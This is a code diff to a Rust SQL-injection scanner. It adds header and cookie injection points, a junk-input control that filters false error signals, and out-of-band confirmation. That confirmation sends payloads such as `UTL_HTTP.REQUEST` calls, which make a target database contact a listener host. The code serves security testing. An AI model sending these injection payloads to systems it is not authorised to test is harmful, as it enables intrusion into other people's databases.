@@ -70,6 +70,16 @@ impl<'a> Scanner<'a> {
             ..Default::default()
         };
 
+        // Header/cookie surface: pin the baseline header value for
+        // every request of this parameter scan.
+        self.surface_header = match &param.location {
+            Location::Header(name) => Some((name.clone(), value.clone())),
+            Location::Cookie(name) => Some((
+                "Cookie".to_string(),
+                cookie_header_with(&self.cfg.headers, name, &value),
+            )),
+            _ => None,
+        };
         let requests_before = self.requests;
         // Baseline stability first: an unstable endpoint cannot produce an
         // oracle. Adaptive: two samples, a third only when borderline.
@@ -90,6 +100,7 @@ impl<'a> Scanner<'a> {
             finding.evidence.push(format!(
                 "baseline unstable (min sim {stability:.2}); oracle results would be unreliable, skipping strong claims"
             ));
+            self.surface_header = None;
             return Ok(finding);
         }
         finding.evidence.push(format!(
@@ -104,23 +115,46 @@ impl<'a> Scanner<'a> {
         // 1) Syntax-break / error differential (weak signal alone), and
         // context inference for the adaptive oracle.
         let mut quote_error = false;
+        let mut error_signal: Option<(i32, String)> = None;
         for probe in [format!("{value}'"), format!("{value}\"")] {
             let (r, fp) = self.fetch_value(param, &probe)?;
             if let Some(sig) = sql_error(&r.body) {
-                quote_error = true;
-                finding.score += 25;
-                finding.evidence.push(format!(
-                    "error differential: probe produced SQL error signature '{sig}' (status {})",
-                    r.status
+                let dbms = dbms_from_error(&r.body)
+                    .map(|d| format!(", DBMS fingerprint: {d}"))
+                    .unwrap_or_default();
+                error_signal = Some((
+                    25,
+                    format!(
+                        "error differential: probe produced SQL error signature '{sig}' (status {}){dbms}",
+                        r.status
+                    ),
                 ));
                 break;
             } else if fp.status >= 500 && baseline.status < 500 {
-                finding.score += 15;
-                finding.evidence.push(format!(
-                    "error differential: probe status {} vs baseline {}",
-                    fp.status, baseline.status
+                error_signal = Some((
+                    15,
+                    format!(
+                        "error differential: probe status {} vs baseline {}",
+                        fp.status, baseline.status
+                    ),
                 ));
                 break;
+            }
+        }
+        if let Some((points, evidence)) = error_signal {
+            // Junk control: a benign-but-weird value must NOT error.
+            // If it does, the 500 came from generic input validation,
+            // not SQL parsing, and the signal is discarded.
+            let (junk, junk_fp) = self.fetch_value(param, &format!("{value}!!##"))?;
+            if sql_error(&junk.body).is_some() || (junk_fp.status >= 500 && baseline.status < 500) {
+                finding.evidence.push(
+                    "error signal discarded: junk control also errors (generic validation, not SQL parsing)"
+                        .into(),
+                );
+            } else {
+                quote_error = true;
+                finding.score += points;
+                finding.evidence.push(evidence);
             }
         }
         let (context, context_conf, context_reason) = infer_context(&name, &value, quote_error);
@@ -203,7 +237,7 @@ impl<'a> Scanner<'a> {
         // 6) Bounded timing, opt-in only. Interleaved AB/BA sampling to
         // cancel drift, at least 3 pairs, robust verdict (median delta,
         // full separation, MAD-based z-score).
-        if self.cfg.allow_timing {
+        if self.cfg.allow_timing && finding.score < 70 {
             let samples = self.cfg.repeats.max(3);
             for (label, slow_payload, fast_payload) in timing_families(context, &value) {
                 let mut slow = Vec::new();
@@ -247,11 +281,50 @@ impl<'a> Scanner<'a> {
             }
         }
 
+        // OOB callback confirmation, only while verdict is open.
+        if finding.score < 70 {
+            if let (Some(port), Some(hits)) = (self.cfg.oob_listen, self.oob_hits.clone()) {
+                let host = self
+                    .cfg
+                    .oob_host
+                    .clone()
+                    .unwrap_or_else(|| "127.0.0.1".to_string());
+                let token = format!(
+                    "sh{}x{}",
+                    self.requests,
+                    std::time::SystemTime::now()
+                        .duration_since(std::time::UNIX_EPOCH)
+                        .map(|d| d.as_millis() % 1_000_000)
+                        .unwrap_or(0)
+                );
+                let url = format!("http://{host}:{port}/{token}");
+                for payload in [
+                    format!("{value}' AND UTL_HTTP.REQUEST('{url}') IS NOT NULL-- -"),
+                    format!("{value}' AND (SELECT 1 WHERE '{url}'='{url}')-- -"),
+                    format!("{value} AND UTL_HTTP.REQUEST('{url}') IS NOT NULL-- -"),
+                ] {
+                    let _ = self.fetch_value(param, &payload);
+                }
+                std::thread::sleep(Duration::from_millis(500));
+                if hits.lock().unwrap().iter().any(|h| h.contains(&token)) {
+                    finding.score += 70;
+                    finding
+                        .evidence
+                        .push(format!("OOB callback received at listener (token {token})"));
+                } else {
+                    finding
+                        .evidence
+                        .push("OOB payloads sent, no callback received".into());
+                }
+            }
+        }
+
         finding.score = finding.score.min(100);
         finding.evidence.push(format!(
             "requests used for this parameter: {}",
             self.requests - requests_before
         ));
+        self.surface_header = None;
         Ok(finding)
     }
 }
